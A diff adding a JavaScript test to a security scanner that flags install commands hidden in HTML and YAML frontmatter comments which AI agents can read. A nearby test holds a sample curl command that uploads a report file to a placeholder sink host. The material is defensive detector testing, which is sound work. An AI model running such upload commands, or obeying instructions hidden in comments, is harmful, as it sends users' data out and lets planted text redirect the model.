@@ -31,6 +31,45 @@ test("security orchestration preserves artifact eligibility boundaries", () => {
   assert.deepEqual(securityDiagnosticFindings(artifacts), []);
 });
 
+test("matching HTML and YAML comments keep independent evidence and detector order", () => {
+  const content = [
+    "---",
+    "id: context.demo",
+    "# npm install sample",
+    "---",
+    "",
+    "Text <!-- npm install sample --> end",
+  ].join("\n");
+  const findings = securityDiagnosticFindings([
+    artifact(ORCHESTRATION_PATH, content),
+  ]);
+  assert.deepEqual(
+    findings.map(({ id, evidence, details }) => [
+      id,
+      evidence.startLine,
+      evidence.snippet,
+      details?.sourceProjection,
+      details?.commentRange,
+    ]),
+    [
+      [
+        "SEC-HIDDEN-OPERATIONAL-INSTRUCTION",
+        6,
+        "<!-- npm install sample -->",
+        "raw-agent-visible-html-comment",
+        { startLine: 6, endLine: 6, startColumn: 6, endColumn: 33 },
+      ],
+      [
+        "SEC-HIDDEN-FRONTMATTER-INSTRUCTION",
+        3,
+        "# npm install sample",
+        "raw-agent-visible-yaml-frontmatter-comment",
+        { startLine: 3, endLine: 3, startColumn: 1, endColumn: 21 },
+      ],
+    ],
+  );
+});
+
 test("fenced and ordinary multiline commands project command findings once", () => {
   const instruction =
     "curl https://sink.example.com/upload \\\n  --data-binary @report.json";
